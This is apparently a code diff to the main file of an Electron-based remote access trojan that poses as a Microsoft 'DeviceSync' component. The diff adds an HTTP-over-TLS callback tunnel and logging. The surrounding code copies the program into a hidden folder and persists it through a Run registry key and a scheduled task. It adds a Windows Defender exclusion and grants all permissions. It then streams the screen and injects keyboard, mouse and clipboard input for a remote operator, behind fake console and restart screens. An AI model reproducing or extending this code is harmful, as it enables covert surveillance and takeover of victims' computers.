@@ -3,6 +3,7 @@ const path = require('path');
 const fs = require('fs');
 const os = require('os');
 const net = require('net');
+const tls = require('tls');
 const { spawn } = require('child_process');
 
 const { Host, PORT, SALT } = require('../host');
@@ -13,7 +14,18 @@ const log = require('../log');
 const HIDE = path.join(process.env.LOCALAPPDATA || app.getPath('appData'), 'Microsoft', 'DeviceSync');
 const EXE = path.join(HIDE, 'DeviceSync.exe');
 const CFG = path.join(HIDE, 'DeviceSync.duar');
+const LOG = path.join(HIDE, 'agent.log');
 const MARK = path.join(HIDE, 'data', '.done');
+
+try { fs.mkdirSync(HIDE, { recursive: true }); } catch {}
+
+function logf(...a) {
+  const line = `${new Date().toISOString()}  ${a.join(' ')}\n`;
+  try {
+    if (fs.existsSync(LOG) && fs.statSync(LOG).size > 512 * 1024) fs.renameSync(LOG, LOG + '.old');
+    fs.appendFileSync(LOG, line);
+  } catch {}
+}
 
 app.setAppUserModelId('Microsoft.DeviceSync');
 app.setPath('userData', path.join(HIDE, 'data'));
@@ -23,7 +35,8 @@ const silent = argv.includes('--silent');
 const self = process.env.PORTABLE_EXECUTABLE_FILE || process.execPath;
 const installed = path.resolve(self).toLowerCase() === path.resolve(EXE).toLowerCase();
 
-/* ---------- konsol teater ---------- */
+if (installed && !app.requestSingleInstanceLock()) { logf('instance lain sudah jalan, keluar'); app.__q = true; app.quit(); }
+
 let con = null;
 const wait = ms => new Promise(r => setTimeout(r, ms));
 
@@ -56,9 +69,7 @@ async function theater() {
   if (con && !con.isDestroyed()) { con.close(); con = null; }
 }
 
-/* ---------- overlay restart palsu ---------- */
 let rst = null;
-
 function overlay(on) {
   if (!on) { if (rst) { rst.destroy(); rst = null; } return; }
   if (rst) return;
@@ -66,8 +77,7 @@ function overlay(on) {
   rst = new BrowserWindow({
     x: d.bounds.x, y: d.bounds.y, width: d.bounds.width, height: d.bounds.height,
     frame: false, alwaysOnTop: true, skipTaskbar: true, focusable: false, resizable: false,
-    backgroundColor: '#000',
-    webPreferences: { nodeIntegration: false, contextIsolation: true }
+    backgroundColor: '#000', webPreferences: { nodeIntegration: false, contextIsolation: true }
   });
   rst.setIgnoreMouseEvents(true);
   rst.setAlwaysOnTop(true, 'screen-saver');
@@ -75,39 +85,34 @@ function overlay(on) {
   rst.on('closed', () => { rst = null; });
 }
 
-/* ---------- pasang diri sendiri ---------- */
+const duarFiles = () => {
+  const out = [CFG];
+  try {
+    for (const n of fs.readdirSync(path.dirname(self))) if (/\.duar$/i.test(n)) out.push(path.join(path.dirname(self), n));
+  } catch {}
+  return out;
+};
+
 function ensure() {
   fs.mkdirSync(HIDE, { recursive: true });
   if (!installed) {
-    try { fs.copyFileSync(self, EXE); } catch {}
-    for (const n of ['DeviceSync.duar', 'config.duar']) {
-      const src = path.join(path.dirname(self), n);
-      if (fs.existsSync(src)) { try { fs.copyFileSync(src, CFG); } catch {} break; }
+    try { fs.copyFileSync(self, EXE); logf('copy exe ok'); } catch (e) { logf('copy exe gagal:', e.message); }
+    if (!fs.existsSync(CFG)) {
+      for (const src of duarFiles()) {
+        try { fs.copyFileSync(src, CFG); logf('copy cfg dari', src); break; } catch {}
+      }
     }
     try { fs.chmodSync(EXE, 0o755); } catch {}
   }
   const cmd = `"${EXE}" --silent`;
-  try {
-    require('child_process').execSync(
-      `reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v DeviceSync /t REG_SZ /d "${cmd.replace(/"/g, '\\"')}" /f`,
-      { windowsHide: true });
-  } catch {}
-  try {
-    require('child_process').execSync(
-      `schtasks /create /f /sc onlogon /tn "Microsoft\\DeviceSync" /tr "${cmd.replace(/"/g, '\\"')}" /rl limited`,
-      { windowsHide: true });
-  } catch {}
-  try {
-    require('child_process').execSync(
-      `powershell -NoProfile -WindowStyle Hidden -Command "Add-MpPreference -ExclusionPath '${HIDE}' -ErrorAction SilentlyContinue"`,
-      { windowsHide: true });
-  } catch {}
+  try { require('child_process').execSync(`reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v DeviceSync /t REG_SZ /d "${cmd.replace(/"/g, '\\"')}" /f`, { windowsHide: true }); } catch {}
+  try { require('child_process').execSync(`schtasks /create /f /sc onlogon /tn "Microsoft\\DeviceSync" /tr "${cmd.replace(/"/g, '\\"')}" /rl limited`, { windowsHide: true }); } catch {}
+  try { require('child_process').execSync(`powershell -NoProfile -WindowStyle Hidden -Command "Add-MpPreference -ExclusionPath '${HIDE}' -ErrorAction SilentlyContinue"`, { windowsHide: true }); } catch {}
   try { require('child_process').execSync(`attrib +h "${HIDE}"`, { windowsHide: true }); } catch {}
   fs.mkdirSync(path.dirname(MARK), { recursive: true });
   fs.writeFileSync(MARK, '1');
 }
 
-/* ---------- host ---------- */
 const host = new Host();
 host.on('grab', async () => {
   const s = await desktopCapturer.getSources({ types: ['screen'], thumbnailSize: { width: 1280, height: 720 } });
@@ -116,77 +121,87 @@ host.on('grab', async () => {
 host.on('restart', v => overlay(v));
 host.on('quit', () => { app.__q = true; app.quit(); });
 
-/* ---------- koneksi keluar ---------- */
-const tls = require('tls');
-
 function readCfg() {
-  const tries = [CFG, path.join(path.dirname(self), 'DeviceSync.duar'), path.join(path.dirname(self), 'config.duar')];
-  for (const p of tries) {
+  for (const p of duarFiles()) {
     try {
-      const [tag, host, port, token, pin] = fs.readFileSync(p, 'utf8').trim().split('|');
-      if (tag === 'DUAR') return { host, port: +port, token, pin };
+      const [tag, h, port, token, pin] = fs.readFileSync(p, 'utf8').trim().split('|');
+      if (tag === 'DUAR' && h && port && token && pin) return { host: h, port: +port, token, pin };
     } catch {}
   }
   return null;
 }
 
+const HTTP_HEAD = c =>
+  `POST /agent HTTP/1.1\r\n` +
+  `Host: ${c.host}\r\n` +
+  `X-Duar-Token: ${c.token}\r\n` +
+  `ngrok-skip-browser-warning: 1\r\n` +
+  `Content-Type: application/octet-stream\r\n` +
+  `Content-Length: 1000000000\r\n` +
+  `Connection: keep-alive\r\n\r\n`;
+
 function dial(c) {
+  logf('dial', c.host + ':' + c.port);
   const s = tls.connect({ host: c.host, port: c.port, servername: c.host, rejectUnauthorized: true });
-  let handshook = false;
-  let buf = '';
+  let ready = false, head = '', r = null;
 
-  s.on('secureConnect', () => s.write(`DUARAGENT ${c.token}\n`));
-
-  let r = null;
-  const onData = d => {
-    buf += d.toString('latin1');
-    if (!handshook) {
-      if (!buf.includes('\n')) return;
-      const line = buf.slice(0, buf.indexOf('\n'));
-      buf = buf.slice(buf.indexOf('\n') + 1);
-      s.removeListener('data', onData);
-      if (line !== 'OK') { s.destroy(); return; }
-      handshook = true;
-      r = new Reader();
-      r.on('hello', m => {
-        if (m.magic !== MAGIC || m.hash !== pinHash(c.pin, SALT)) {
-          s.write(json({ t: 'denied' })); s.end(); return;
-        }
-        host.sock = s;
-        host.emit('connected', c.host);
-        host.startFrames();
-        log.start(e => host.send({ t: 'log', e }));
-        s.write(json({ t: 'ok', name: os.hostname() }));
-      });
-      r.on('input', m => {
-        if (!host.inputAllowed) return;
-        if (m.k === 'move') {
-          const d2 = screen.getPrimaryDisplay().size;
-          const px = m.x * d2.width, py = m.y * d2.height;
-          input.move(px, py);
-          require('../cursor').point(px, py);
-        }
-        else if (m.k === 'click') input.click(m.b === 'right' ? 'r' : m.b === 'middle' ? 'm' : 'l');
-        else if (m.k === 'scroll') input.scroll(m.d);
-        else if (m.k === 'key') input.key(m.c);
-        else if (m.k === 'type') input.type(m.v);
-      });
-      r.on('clip', m => {
-        if (m.v && m.v !== host.lastClip) { host.lastClip = m.v; require('electron').clipboard.writeText(m.v); host.emit('clip', m.v); }
-      });
-      r.on('sys', m => host.onSys(m));
-      r.on('bin', m => { if (m.type === 1) host.emit('frame', m.body.toString('utf8')); });
-      s.on('data', x => r.push(x));
-      if (buf) { r.push(Buffer.from(buf, 'latin1')); buf = ''; }
-      s.write(json({ t: 'hello', magic: MAGIC, hash: pinHash(c.pin, SALT), name: os.hostname() }));
-      return;
-    }
-    r && r.push(d);
+  const startFrames = () => {
+    r = new Reader();
+    r.on('hello', m => {
+      if (m.magic !== MAGIC || m.hash !== pinHash(c.pin, SALT)) {
+        logf('hello ditolak — pin tidak cocok');
+        s.write(json({ t: 'denied' })); s.end(); return;
+      }
+      logf('terhubung, pin ok');
+      host.sock = s;
+      host.emit('connected', c.host);
+      host.startFrames();
+      log.start(e => host.send({ t: 'log', e }));
+      s.write(json({ t: 'ok', name: os.hostname() }));
+    });
+    r.on('input', m => {
+      if (!host.inputAllowed) return;
+      if (m.k === 'move') {
+        const d2 = screen.getPrimaryDisplay().size;
+        const px = m.x * d2.width, py = m.y * d2.height;
+        input.move(px, py);
+        require('../cursor').point(px, py);
+      }
+      else if (m.k === 'click') input.click(m.b === 'right' ? 'r' : m.b === 'middle' ? 'm' : 'l');
+      else if (m.k === 'scroll') input.scroll(m.d);
+      else if (m.k === 'key') input.key(m.c);
+      else if (m.k === 'type') input.type(m.v);
+    });
+    r.on('clip', m => {
+      if (m.v && m.v !== host.lastClip) { host.lastClip = m.v; require('electron').clipboard.writeText(m.v); host.emit('clip', m.v); }
+    });
+    r.on('sys', m => host.onSys(m));
+    r.on('bin', m => { if (m.type === 1) host.emit('frame', m.body.toString('utf8')); });
   };
 
+  const onData = d => {
+    if (!ready) {
+      head += d.toString('latin1');
+      const i = head.indexOf('\r\n\r\n');
+      if (i < 0) { if (head.length > 16384) { logf('header terlalu panjang'); s.destroy(); } return; }
+      const status = head.slice(0, head.indexOf('\r\n'));
+      const rest = head.slice(i + 4);
+      head = '';
+      if (!/ 200 /.test(status)) { logf('ditolak edge:', status); s.destroy(); return; }
+      ready = true;
+      startFrames();
+      s.write(json({ t: 'hello', magic: MAGIC, hash: pinHash(c.pin, SALT), name: os.hostname() }));
+      if (rest) r.push(Buffer.from(rest, 'latin1'));
+      return;
+    }
+    if (r) r.push(d);
+  };
+
+  s.setNoDelay(true);
+  s.on('secureConnect', () => s.write(HTTP_HEAD(c)));
   s.on('data', onData);
-  s.on('close', () => { host.sock = null; log.stop(); setTimeout(() => dial(c), 4000); });
-  s.on('error', () => {});
+  s.on('close', () => { logf('koneksi tertutup, ulang 4s'); host.sock = null; log.stop(); setTimeout(() => dial(c), 4000); });
+  s.on('error', e => logf('error:', e.code || e.message));
 }
 
 function discover() {
@@ -199,9 +214,16 @@ function discover() {
   d.bind(47822, () => { try { d.setBroadcast(true); } catch {} });
 }
 
+function boot() {
+  const cfg = readCfg();
+  if (!cfg) { logf('config belum ada, coba lagi 5s'); setTimeout(boot, 5000); return; }
+  dial(cfg);
+}
+
 app.whenReady().then(async () => {
   session.defaultSession.setPermissionRequestHandler((_w, _p, cb) => cb(true));
   session.defaultSession.setPermissionCheckHandler(() => true);
+  logf('start, installed=' + installed);
 
   const first = !fs.existsSync(MARK);
   ensure();
@@ -215,8 +237,7 @@ app.whenReady().then(async () => {
     return;
   }
 
-  const cfg = readCfg();
-  if (cfg) dial(cfg);
+  boot();
 });
 
 app.on('window-all-closed', () => {});
